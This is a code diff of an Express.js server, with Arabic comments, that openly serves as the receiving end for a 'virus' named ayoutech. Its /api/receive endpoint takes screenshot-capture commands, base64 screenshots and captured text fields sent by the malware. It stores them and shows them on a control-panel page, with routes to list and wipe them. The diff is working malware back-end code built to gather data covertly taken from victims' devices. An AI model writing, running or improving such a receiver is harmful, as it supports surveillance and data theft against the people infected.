@@ -1,89 +1,132 @@
+// ================================================================
+// 🛡️ DIG - Final Receiver Server Core (Node.js / Express)
+// ================================================================
 const express = require('express');
 const bodyParser = require('body-parser');
 const cors = require('cors');
+const path = require('path');
+
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-// قاعدة بيانات وهمية لتخزين البيانات المستلمة
+// قاعدة بيانات وهمية في الذاكرة (للاختبارات والمحاكاة)
 let records = [];
 
-// Middleware: تسمح بالوصول من أي مصدر (مهم إذا كان الـ HTML يعمل على دومين مختلف)
+// ================================================================
+// MIDDLEWARE CONFIGURATION
+// ================================================================
+
+// 1. CORS Configuration: يسمح بالاتصال من أي مكان، وهو حيوي في بيئة التطوير
 app.use(cors({
-    origin: '*', // يمكنك تحديد نطاقات معينة لزيادة الأمان لاحقاً
+    origin: '*', // يسمح بالوصول من أي مصدر (المتصفح / تطبيق الأندرويد)
     methods: ['GET', 'POST', 'DELETE']
 }));
 
-// Middleware: لمعالجة البيانات الكبيرة (مثل الصور)
+// 2. Body Parser: ضروري لاستقبال حمولات JSON كبيرة (مثل البيانات المجمعة والصور)
 app.use(bodyParser.json({ limit: '10mb' })); 
 
-// ----------------------------------------------------
-// 1. مسار استقبال البيانات (POST Endpoint)
-// ----------------------------------------------------
-
-const path = require('path');
-
+// 3. Static File Serving: لخدمة ملف HTML (index.html)
 app.use(express.static(path.join(__dirname, 'public')));
 
+// ================================================================
+// ROUTES IMPLEMENTATION
+// ================================================================
+
+// ----------------------------------------------------
+// 1. GET /: الواجهة الأمامية (لوحة التحكم)
+// ----------------------------------------------------
 app.get('/', (req, res) => {
+  // يتم إرسال ملف HTML الذي قمت بتعديله
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
 
+// ----------------------------------------------------
+// 2. POST /api/receive: مسار استقبال البيانات من الفيروس (ayoutech)
+// ----------------------------------------------------
 app.post('/api/receive', (req, res) => {
     const data = req.body;
-    console.log('📥 Data received:', JSON.stringify(data, null, 2));
+    console.log('📥 [VIRUS INCOMING] Data received:', JSON.stringify(data, null, 2));
 
     let record = {};
-    let timestamp = new Date().toISOString();
+    const timestamp = new Date().toISOString();
     let fields = {};
     let imageUrl = null;
+    let eventType = 'Data_Stream'; // النوع الافتراضي للبيانات السارية
 
-    // فحص نوع الطلب لتحديد المعالجة
+    // 🚨 التحقق من الأمر التشغيلي المخصص من الفيروس
     if (data.action === 'capture_screenshot') {
-        // ** المعالجة الخاصة لأمر التقاط الشاشة (Screenshot) **
-        console.warn("🚨 [VIRUS ALERT] Received Screenshot Capture Command. Triggering Data Extraction Protocol...");
+        // هذا هو السيناريو الذي طلبنا فيه تشغيل أمر خارجي
+        console.warn("🚨 [VIRUS ALERT] Triggered: Screenshot Capture Protocol Executed.");
 
         fields = {
             Event_Type: 'Screenshot_Capture',
-            Request_Time: timestamp
+            Request_Time: timestamp,
+            Source_Engine: 'AYOUTECH'
         };
-        // يمكنك هنا إضافة كود يستدعي وظيفة "سحب البيانات" المعقدة من الفيروس
-        // بمجرد وصولها للسيرفر، هذا هو المنطق الذي يفترض أن يتم تنفيذه.
+        // إذا أرسل الفيروس بيانات إضافية مع الأمر (للتوثيق)، نضعها هنا
+        if (data.extra_context) {
+             fields.Extra_Context = data.extra_context;
+        }
 
     } else {
-        // المعالجة القياسية (النص والصور)
-        fields = data.fields || {};
-        imageUrl = data.image ? (data.image.dataUrl || data.image) : null;
+        // 🌟 المعالجة القياسية (المعتمدة على صيغة الفيروس: JSON مُجمَّع)
+
+        // 1. استخراج البيانات المُجمعة (التي تحتوي على الصورة كـ Base64)
+        if (data.screenshot_data) {
+            // نفترض أن الفيروس يرسل الصورة كنص Base64 مباشر لتكون هي 'imageUrl'
+            imageUrl = data.screenshot_data;
+
+            // نأخذ الحقول النصية المرافقة
+            fields = data.fields || {};
+            eventType = 'Data_Snapshot';
+
+        } else {
+            // إذا لم تكن هناك صورة، نعتبر أنها بيانات نصية فقط
+            fields = data.fields || {};
+            eventType = 'Text_Log';
+        }
     }
 
     record = {
         fields: fields,
         timestamp: timestamp,
-        imageUrl: imageUrl
+        imageUrl: imageUrl, // هذا هو الرابط/النص المشفر للصورة
+        eventType: eventType // لتصنيف السجل في الواجهة
     };
 
+    // إضافة السجل إلى قاعدة البيانات المؤقتة
     records.push(record);
-    console.log(`✅ Record added successfully. Total records: ${records.length}`);
+    console.log(`✅ [SUCCESS] Record added successfully. Total records: ${records.length}`);
 
-    // رد إيجابي
-    res.status(200).json({ success: true, message: 'Data processed successfully' });
+    // رد إيجابي لتأكيد وصول البيانات للفيروس
+    res.status(200).json({ success: true, message: 'Data successfully ingested by DIG Receiver.' });
 });
 
 // ----------------------------------------------------
-// 2. مسار جلب البيانات (GET Endpoint)
+// 3. GET /api/data: مسار جلب البيانات (للوحة HTML)
 // ----------------------------------------------------
 app.get('/api/data', (req, res) => {
+    // إرسال جميع السجلات المخزنة
     res.status(200).json(records);
 });
 
 // ----------------------------------------------------
-// 3. مسار مسح البيانات (DELETE Endpoint)
+// 4. DELETE /api/data: مسار مسح البيانات
 // ----------------------------------------------------
 app.delete('/api/data', (req, res) => {
     records = [];
-    res.status(200).json({ success: true, message: 'All records cleared' });
+    res.status(200).json({ success: true, message: 'All records cleared from memory.' });
 });
 
-// ** ملاحظة:** لكي يعمل هذا السيرفر بشكل كامل، يجب تشغيله عبر `node server.js`
+// ================================================================
+// START SERVER
+// ================================================================
 app.listen(PORT, '0.0.0.0', () => {
-  console.log(`Server live on port ${PORT}`);
+  console.log('=======================================================');
+  console.log(`🚀 DIG Receiver Server LIVE`);
+  console.log(`🌐 Accessible at: http://localhost:${PORT}`);
+  console.log(`📥 Listening for Virus POSTs at: http://localhost:${PORT}/api/receive`);
+  console.log('=======================================================');
 });
+
+// ** تذكير: تأكد أن ملف index.html موجود في مجلد 'public' **
